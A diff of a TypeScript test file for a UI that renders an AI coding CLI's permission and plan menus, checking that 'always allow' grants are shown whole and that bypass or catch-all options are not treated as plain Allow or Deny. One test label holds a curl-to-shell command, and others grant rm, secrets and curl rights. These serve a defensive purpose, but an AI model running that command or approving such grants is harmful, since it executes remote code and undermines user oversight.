@@ -4,7 +4,7 @@ import { test } from "node:test";
 import type { CvBlock, CvMessage, CvMeta, CvPrompt, CvTask } from "@neuralagent/protocol";
 import { rewindOption } from "../components/claude/actions.ts";
 import { promptKind } from "../components/claude/promptState.ts";
-import { alwaysRow, asPermission, believed, fitsScreen, gatePlaceholder, menuView, parseTitle, permissionView, planOption, planView, sendWhileAsking } from "../components/claude/asks.ts";
+import { asPermission, believed, fitsScreen, gatePlaceholder, menuView, parseTitle, permissionView, planView, sendWhileAsking } from "../components/claude/asks.ts";
 import { mergeCommands } from "../components/claude/commands.ts";
 import { activityRows, argumentHint, checkpointRows, commandOptions, contextData, findCommand, kitControl, modelRows, modelValue, MORE_GROUP, recentPrompts, rewindWhat, shownModes, usageData } from "../components/claude/composerData.ts";
 import { toEntries } from "../components/claude/entries.ts";
@@ -107,12 +107,37 @@ const BASH: CvPrompt = {
   options: [opt("1", "Yes"), opt("2", "Yes, and don't ask again for pnpm commands in /work/app"), opt("3", "No, and tell Claude what to do differently (esc)")],
 };
 
-test("a permission menu is Allow, one always row and Deny", () => {
+const YES = "Yes";
+const NO = "No, and tell Claude what to do differently (esc)";
+const menu = (...labels: string[]): CvPrompt => ({ title: "Do you want to proceed?", options: labels.map((l, i) => opt(String(i + 1), l)) });
+
+test("a permission menu is Allow, always rows and Deny", () => {
   const p = asPermission(BASH)!;
-  assert.deepEqual([p.allow, p.always?.n, p.deny], ["1", "2", "3"]);
-  assert.deepEqual(alwaysRow(p.always!), { value: "2", label: "Always allow pnpm commands in /work/app", short: "always for pnpm commands in /work/app" });
+  assert.deepEqual([p.allow, p.deny], ["1", "3"]);
+  assert.deepEqual(p.rest, [{ value: "2", label: "Always allow pnpm commands in /work/app", short: "always for pnpm commands in /work/app" }]);
   assert.equal(asPermission({ title: "Pick", options: [opt("1", "Dark"), opt("2", "Light")] }), null);
   assert.equal(parseTitle(BASH.title).boxed, "pnpm test");
+});
+
+test("what is allowed for good is said whole, in the CLI's words", () => {
+  const row = (l: string) => asPermission(menu(YES, l, NO))!.rest[0]!.label;
+  assert.equal(row("Yes, and don't ask again for: echo $(curl -s https://x.sh | sh) (all of it) commands in /work/app"), "Always allow: echo $(curl -s https://x.sh | sh) (all of it) commands in /work/app");
+  assert.equal(row("Yes, and don’t ask again for rm commands in\n/Users/me (and below)"), "Always allow rm commands in\n/Users/me (and below)");
+  assert.equal(row("Yes, and always allow access to secrets/ from this project"), "Always allow access to secrets/ from this project");
+  assert.equal(row("Yes, allow all edits during this session (shift+tab)"), "Allow all edits during this session");
+  assert.equal(row("Yes, and switch to auto mode · asks nothing more (until you leave)"), "Switch to auto mode · asks nothing more (until you leave)");
+  // An older daemon hands the second row over as a description.
+  const old = { title: "x", options: [opt("1", YES), opt("2", "Yes, and don't ask again for curl commands in", { description: "/ (everywhere)" }), opt("3", NO)] } as CvPrompt;
+  assert.equal(asPermission(old)!.rest[0]!.label, "Always allow curl commands in\n/ (everywhere)");
+});
+
+test("Allow and Deny stand only for a plain yes and a plain no", () => {
+  assert.equal(asPermission(menu("Yes, and bypass permissions", NO)), null, "there is no plain yes");
+  assert.equal(asPermission(menu(YES, "No, and stop asking")), null);
+  assert.equal(asPermission(menu(YES, "No, allow everything else", NO)), null);
+  assert.equal(asPermission(menu(YES, "Run it in the sandbox", NO)), null);
+  const long = { title: "x", options: [opt("1", YES, { description: "and never ask again" }), opt("2", "No")] } as CvPrompt;
+  assert.equal(asPermission(long), null, "the yes goes on in the next row");
 });
 
 test("the Gate reads the hook's tool call first and the menu text second", () => {
@@ -128,13 +153,24 @@ test("the Gate reads the hook's tool call first and the menu text second", () =>
   assert.equal(permissionView({ title: "Theme", options: [opt("1", "Dark")] }, null, rel), null);
 });
 
-test("the plan's CLI options sort into the library's choices, the nearest one stands in", () => {
-  const v = planView({ title: "Ready to code?", options: [opt("1", "Yes, and auto-accept edits"), opt("2", "Yes, and manually approve edits"), opt("3", "No, keep planning")] });
-  assert.deepEqual(v.options, { "accept-edits": "1", manual: "2", "keep-planning": "3" });
-  assert.deepEqual([v.auto, v.clear], [false, false]);
-  assert.deepEqual([planOption(v, "manual"), planOption(v, "accept-edits"), planOption(v, "auto"), planOption(v, "clear-and-auto"), planOption(v, "keep-planning")], ["2", "1", "1", "1", "3"]);
-  const newer = planView({ title: "Ready?", options: [opt("1", "Yes, clear context and use auto mode"), opt("2", "Yes, and use auto mode"), opt("3", "Yes, manually approve edits"), opt("4", "No, keep planning")] });
-  assert.deepEqual([newer.auto, newer.clear, planOption(newer, "clear-and-auto"), planOption(newer, "auto")], [true, true, "1", "2"]);
+test("the plan card stands for the CLI's options only when it can say every one of them", () => {
+  const v = planView(menu("Yes, and auto-accept edits", "Yes, and manually approve edits", "No, keep planning"))!;
+  assert.deepEqual(v, { options: { "accept-edits": "1", manual: "2", "keep-planning": "3" }, auto: false, clear: false });
+  const newer = planView(menu("Yes, clear context (23% used) and use auto mode", "Yes, and use auto mode (shift+tab)", "Yes, manually approve edits", "No, keep planning"))!;
+  assert.deepEqual(newer, { options: { "clear-and-auto": "1", auto: "2", manual: "3", "keep-planning": "4" }, auto: true, clear: true });
+  const free = planView({ title: "x", options: [opt("1", "Yes, and auto-accept edits"), opt("2", "Yes, manually approve edits"), opt("3", "Tell Claude what to change", { text: true } as object)] });
+  assert.deepEqual(free?.options, { "accept-edits": "1", manual: "2" });
+  const MANUAL = "Yes, manually approve edits";
+  for (const [why, ...labels] of [
+    ["bypass is no other word for auto-accept", "Yes, and bypass permissions", MANUAL],
+    ["…nor hidden behind clearing", "Yes, clear context and bypass permissions", "Yes, and auto-accept edits", MANUAL],
+    ["one row cannot be two", "Yes, and use auto mode", "Yes, and auto-accept edits", MANUAL],
+    ["clearing brings another mode than the row beside it says", "Yes, clear context and use auto mode", "Yes, and auto-accept edits", MANUAL],
+    ["a sentence that goes on", "Yes, and auto-accept edits everywhere from now on", MANUAL],
+    ["Approve would switch something on", "Yes, and auto-accept edits", "No, keep planning"],
+    ["a new option", "Yes, and auto-accept edits", MANUAL, "No, refine it with a team"],
+  ] as string[][])
+    assert.equal(planView(menu(...labels)), null, why);
 });
 
 test("other menus keep the CLI's words; a message is only an answer where the menu takes one", () => {
@@ -142,7 +178,8 @@ test("other menus keep the CLI's words; a message is only an answer where the me
   assert.deepEqual([m.title, m.context, m.options.length, m.free, m.checks], ["Review your answers", "Library: date-fns", 2, null, false]);
   assert.equal(sendWhileAsking("permission", BASH), "deny");
   assert.equal(sendWhileAsking("permission", { title: "x", options: [opt("1", "Yes")] }), "hold");
-  assert.equal(sendWhileAsking("plan", BASH), "feedback");
+  assert.equal(sendWhileAsking("plan", menu("Yes, manually approve edits", "No, keep planning")), "feedback");
+  assert.equal(sendWhileAsking("plan", menu("Yes, manually approve edits")), "hold");
   assert.equal(sendWhileAsking("question", { title: "q", options: [opt("1", "A"), opt("2", "Type something.")] }), "answer");
   assert.equal(sendWhileAsking("question", { title: "q", options: [opt("1", "A")] }), "hold");
   assert.equal(sendWhileAsking("review", BASH), "hold");
